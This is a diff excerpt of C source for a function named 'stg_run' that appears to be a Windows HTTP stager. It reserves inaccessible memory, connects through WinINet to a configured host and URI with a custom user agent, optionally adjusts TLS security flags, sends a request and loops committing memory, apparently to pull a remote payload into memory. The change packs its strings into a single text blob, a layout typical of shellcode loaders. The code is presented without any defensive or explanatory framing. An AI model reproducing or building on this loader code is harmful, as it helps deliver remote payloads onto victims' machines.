@@ -84,19 +84,19 @@ unsigned long stg_run(struct stg * s) {
 
 #if STG_S_RESERVE == 0
     s->base = s->VirtualAlloc(0, STG_RESERVE, STG_MEM_RESERVE, STG_PAGE_NOACCESS);
-    hnet = InternetOpenA(s->stg_ua, 0, 0, 0, 0);
+    hnet = InternetOpenA(s->text + STG_O_UA, 0, 0, 0, 0);
 #else
-    hnet = InternetOpenA(s->stg_ua, 0, 0, 0, 0);
+    hnet = InternetOpenA(s->text + STG_O_UA, 0, 0, 0, 0);
     s->base = s->VirtualAlloc(0, STG_RESERVE, STG_MEM_RESERVE, STG_PAGE_NOACCESS);
 #endif
     if (s->base == NULL)
         return stg_fail(s, STG_E_ALLOC);
     if (hnet == NULL)
         return stg_fail(s, STG_E_IO + 1);
-    hcon = InternetConnectA(hnet, s->stg_host, s->stg_port, 0, 0, 3, 0, 0);
+    hcon = InternetConnectA(hnet, s->text + STG_O_HOST, (unsigned short)s->stg_port, 0, 0, 3, 0, 0);
     if (hcon == NULL)
         return stg_fail(s, STG_E_IO + 2);
-    hreq = HttpOpenRequestA(hcon, verb, s->stg_uri, 0, 0, 0, s->stg_flags, 0);
+    hreq = HttpOpenRequestA(hcon, verb, s->text + STG_O_URI, 0, 0, 0, s->stg_flags, 0);
     if (hreq == NULL)
         return stg_fail(s, STG_E_IO + 3);
 #ifdef STG_SSL
@@ -104,7 +104,7 @@ unsigned long stg_run(struct stg * s) {
     InternetSetOptionA(hreq, 31, &sec, 4);
 #endif
     /* the other headers, each "Name: value\r\n"; an empty string adds none */
-    if (!HttpSendRequestA(hreq, s->stg_headers, s->stg_headers[0] ? -1 : 0, 0, 0))
+    if (!HttpSendRequestA(hreq, s->text + STG_O_HEADERS, s->text[STG_O_HEADERS] ? -1 : 0, 0, 0))
         return stg_fail(s, STG_E_IO + 4);
     for (;;) {
         if (!stg_commit(s))
